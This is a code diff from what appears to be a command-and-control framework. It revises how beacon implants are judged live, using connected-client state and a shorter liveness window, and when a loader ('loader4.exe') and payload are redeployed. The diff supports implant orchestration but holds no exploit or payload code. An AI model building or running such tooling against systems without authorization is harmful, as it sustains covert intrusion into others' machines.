@@ -65,7 +65,7 @@ HANDOFF_SHELL_RETRY_S: float = 5.0
 DEFAULT_ROUNDS: int = 16
 HANDOFF_REARM_S: float = 600.0
 HANDOFF_INFLIGHT_S: float = 900.0
-BEACON_LIVENESS_S: float = 120.0
+BEACON_LIVENESS_S: float = 45.0
 _MARKER_PREFIX: str = "beacon_handoff_"
 _marker_lock = threading.Lock()
 
@@ -187,19 +187,22 @@ def _beacon_checkin(
     expected = str(client_id or payload.get("beacon_client_id", "") or "").strip()
     history_cfg = BeaconHistoryConfig(base_dir=Path(sessions_dir).parent)
     try:
+        live_clients = connected_clients(cfg, payload)
+    except Exception:
+        live_clients = set()
+    try:
         history = read_records(expected, config=history_cfg)
     except Exception:
         history = []
     for row in reversed(history):
         ips = {ip.strip() for ip in str(row.get("ips", "") or "").split(",")}
         if target in ips:
-            return expected or str(row.get("client", "") or ""), str(row.get("timestamp", "") or "")
-    try:
-        if expected and expected in connected_clients(cfg, payload):
-            stamp = str(history[-1].get("timestamp", "") or "") if history else datetime.now(UTC).isoformat()
-            return expected, stamp
-    except Exception:
-        pass
+            found = expected or str(row.get("client", "") or "")
+            if found and found in live_clients:
+                return found, datetime.now(UTC).isoformat()
+            return found, str(row.get("timestamp", "") or "")
+    if expected and expected in live_clients:
+        return expected, datetime.now(UTC).isoformat()
     try:
         found = beacon_for_target(target, config=cfg, payload=payload)
     except Exception:
@@ -207,6 +210,8 @@ def _beacon_checkin(
     if not found:
         return "", ""
     client_id = found
+    if client_id in live_clients:
+        return client_id, datetime.now(UTC).isoformat()
     stamp = ""
     try:
         history = read_records(client_id, config=history_cfg)
@@ -232,10 +237,11 @@ def _beacon_is_live(target: str, sessions_dir: Path, client_id: str = "") -> boo
             reports the target is accepted.
 
     Returns:
-        True when a beacon for the target reported within the liveness
-        window (``BEACON_LIVENESS_S``), which is sized for the staged
-        beacon's poll cadence (6s sleep): anything older means the
-        implant is gone or unreachable and a fresh deploy is correct.
+        True when a beacon for the target is connected to the C2 or its
+        latest result landed within ``BEACON_LIVENESS_S``. The connected
+        set is canonical for polling beacons; the short result window
+        only covers C2 state lag, so an old result can never skip a
+        delivery fallback.
     """
     return bool(_live_beacon_client(target, sessions_dir, client_id))
 
@@ -1394,7 +1400,7 @@ _CHAIN_PREP_STEPS: str = (
 _CHAIN_PREP_DEADLINE_S: float = 1800.0
 _CHAIN_PREP_POLL_S: float = 15.0
 _CHAIN_PREP_MTIME_SKEW_S: float = 5.0
-_COMPRESSLOADER_CHECKIN_WAIT_S: float = 300.0
+_COMPRESSLOADER_CHECKIN_WAIT_S: float = 420.0
 _LOADER_NAME: str = "loader4.exe"
 _STAGE_NAME: str = "payload.bin"
 
